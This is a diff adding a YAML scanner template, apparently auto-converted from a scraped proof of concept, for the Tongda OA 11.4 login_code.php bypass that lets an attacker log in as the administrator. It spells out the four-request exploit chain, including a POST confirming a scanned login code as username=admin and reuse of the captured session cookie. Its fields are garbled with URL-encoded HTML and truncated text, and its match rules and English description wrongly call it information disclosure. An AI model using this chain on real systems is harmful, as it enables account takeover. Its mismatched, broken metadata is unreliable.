@@ -1,0 +1,130 @@
+Id:
+VulnIde: 'vuln-Tss-6479'
+Name: '通达 11.4 login_code.php 任意在线用户登录漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: GET
+    Url: '//ispirit/login_code.php'
+    Headers: |-
+      User-Agent: Mozilla/4.0 (compatible; MSIE 7.0; Windows NT 6.0; Acoo Browser; SLCC1; .NET CLR 2.0.50727; Media Center PC 5.0; .NET CLR 3.0.04506)
+      Accept: */*
+    PostData: |-
+      - |
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+  - Method: POST
+    Url: '//general/login_code_scan.php'
+    Headers: |-
+      User-Agent: Mozilla/4.0 (compatible; MSIE 7.0; Windows NT 6.0; Acoo Browser; SLCC1; .NET CLR 2.0.50727; Media Center PC 5.0; .NET CLR 3.0.04506)
+      Accept: */*
+      Content-Type: application/x-www-form-urlencoded
+    PostData: |-
+      codeuid=%7B§codeuid§%7D&uid=1&source=pc&type=confirm&username=admin
+      - |
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+  - Method: GET
+    Url: '//ispirit/login_code_check.php?codeuid=%7B§codeuid§%7D'
+    Headers: |-
+      User-Agent: python-requests/2.25.1
+      Accept: */*
+    PostData: |-
+      - |
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+  - Method: GET
+    Url: '//general/index.php'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:104.0) Gecko/20100101 Firefox/104.0
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8
+      DNT: 1
+      Cookie: PHPSESSID=§phpsessid§; path=/
+      redirects: true
+      extractors: 
+    PostData: |-
+      - type: regex
+      name: codeuid
+      part: body
+      internal: true
+      regex:
+      - "[0-9A-Z-]{36}"
+      - type: regex
+      name: phpsessid
+      part: header
+      internal: true
+      regex:
+      - "[0-9a-z]{26}"
+      matchers-condition: and
+      matchers:
+      - type: word
+      words:
+      - "\u83dc\u5355"
+      - type: dsl
+      dsl:
+      - "len(body)>10000"%3C/pre%3E%3Cp data-lake-id="u3e6b0985" id="u3e6b0985"%3E
+      %3Cimg src="/ueditor/php/upload/image/20240716/1721101050722612.png" title="通达 11.4 login_code.php 任意在线用户登录漏洞" alt="1717418428736-56beaf06-028a-4d7c-bfb0-5ff6896378f9.png"%3E%3C/img%3E
+      %3C/p%3E
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      password
+      username
+      database
+      jdbc:
+      mysql://
+      配置
+      password=
+      DB_PASSWORD
+      api_key
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-200'
+CvssScore: '6.5'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】通达 11.4 login_code.php 任意在线用户登录漏洞
+  
+  【复现要点（语料节选）】
+  %3C!doctype lake%3E%3Cmeta name="doc-version" content="1" /%3E%3Cmeta name="viewport" content="fixed" /%3E%3Cmeta name="typography" content="classic" /%3E%3Cmeta name="paragraphSpacing" content="relax" /%3E%3Ch3 data-lake-id="SHcZY" id="SHcZY"%3E%3Cspan data-lake-id="u0cf798b2" id="u0cf798b2" style="color: rgb(51, 51, 51)"%3E0x01 漏洞描述%3C/span%3E%3C/h3%3E%3Cp data-lake-id="u30f4510f" id="u30f4510f"%3E%3Cspan data-lake-id="ub56fb248" id="ub56fb248" class="lake-fontsize-12" style="color: rgb(77, 77, 77)"%3E通达OA是一套办公系统。攻击者通过构造恶意请求，可以直接绕过登录验证逻辑，伪装为系统管理员身份登录OA系统。%3C/span%3E%3C/p%3E%3Cp data-lake-id="u8b7829d7" id="u8b7829d7"%3E%3Cspan data-lake-id="ud69df6c9" id="ud69df6c9" class="lake-fontsize-12" style="color: rgb(77, 77, 77)"%3E影响版本：通达OA2017、V11.X<V11.5%3C/span%3E%3C/p%3E%3Ch3 data-lake-id="oi7Nn" id="oi7Nn"%3E%3Cspan data-lake-id="u76a6429e" id="u76a6429e" style="color: rgb(51, 51, 51)"%3E0x02 漏洞环境%3C/span%3E%3C/h3%3E%3Cp data-lake-id="u0d656572" id="u0d656572"%3E%3Cspan data-lake-id="u4b0a9b5e" id="u4b0a9b5e" class="lake-fontsize-12" style="color: rgb(77, 77, 77)"%3Efofa：app="TDXK-通达OA"%3C/span%3E%3C/p%3E%3Cp data-lake-id="u01613a7d" id="u01613a7d"%3E
+  %3Cimg src="/ueditor/php/uploa
+  
+  【判定依据】响应体出现敏感信息特征（配置项/密码/连接串）即判定。
+  【语料来源】xsssql（xsssql/aid-14485）
+Solution: |-
+  关闭调试与详细错误输出，移除敏感配置/备份文件，最小化接口返回字段。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=114485
+PocType: yaml
+PocNum: 4
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 通达 11.4 login_code.php 任意在线用户登录漏洞
+    Description: |
+      【语料描述】通达 11.4 login_code.php 任意在线用户登录漏洞
+      
+      【复现要点（语料节选）】
+      %3C!doctype lake%3E%3Cmeta name="doc-version" content="1" /%3E%3Cmeta name="viewport" content="fixed" /%3E%3Cmeta name="typography" content="classic" /%3E%3Cmeta name="paragraphSpacing" content="relax" /%3E%3Ch3 data-lake-id="SHcZY" id="SHcZY"%3E%3Cspan data-lake-id="u0cf798b2" id="u0cf798b2" style="color: rgb(51, 51, 51)"%3E0x01 漏洞描述%3C/span%3E%3C/h3%3E%3Cp data-lake-id="u30f4510f" id="u30f4510f"%3E%3Cspan data-lake-id="ub56fb248" id="ub56fb248" class="lake-fontsize-12" style="color: rgb(77, 77, 77)"%3E通达OA是一套办公系统。攻击者通过构造恶意请求，可以直接绕过登录验证逻辑，伪装为系统管理员身份登录OA系统。%3C/span%3E%3C/p%3E%3Cp data-lake-id="u8b7829d7" id="u8b7829d7"%3E%3Cspan data-lake-id="ud69df6c9" id="ud69df6c9" class="lake-fontsize-12" style="color: rgb(77, 77, 77)"%3E影响版本：通达OA2017、V11.X<V11.5%3C/span%3E%3C/p%3E%3Ch3 data-lake-id="oi7Nn" id="oi7Nn"%3E%3Cspan data-lake-id="u76a6429e" id="u76a6429e" style="color: rgb(51, 51, 51)"%3E0x02 漏洞环境%3C/span%3E%3C/h3%3E%3Cp data-lake-id="u0d656572" id="u0d656572"%3E%3Cspan data-lake-id="u4b0a9b5e" id="u4b0a9b5e" class="lake-fontsize-12" style="color: rgb(77, 77, 77)"%3Efofa：app="TDXK-通达OA"%3C/span%3E%3C/p%3E%3Cp data-lake-id="u01613a7d" id="u01613a7d"%3E
+      %3Cimg src="/ueditor/php/uploa
+      
+      【判定依据】响应体出现敏感信息特征（配置项/密码/连接串）即判定。
+      【语料来源】xsssql（xsssql/aid-14485）
+    Solution: |
+      关闭调试与详细错误输出，移除敏感配置/备份文件，最小化接口返回字段。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Information Disclosure (xsssql aid-14485)
+    Description: |
+      [Corpus] Information Disclosure in the component described by the article (aid-14485). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Disable debug and verbose errors, remove sensitive config/backup files, and minimize fields returned by APIs.
+    AffectedProducts: ""
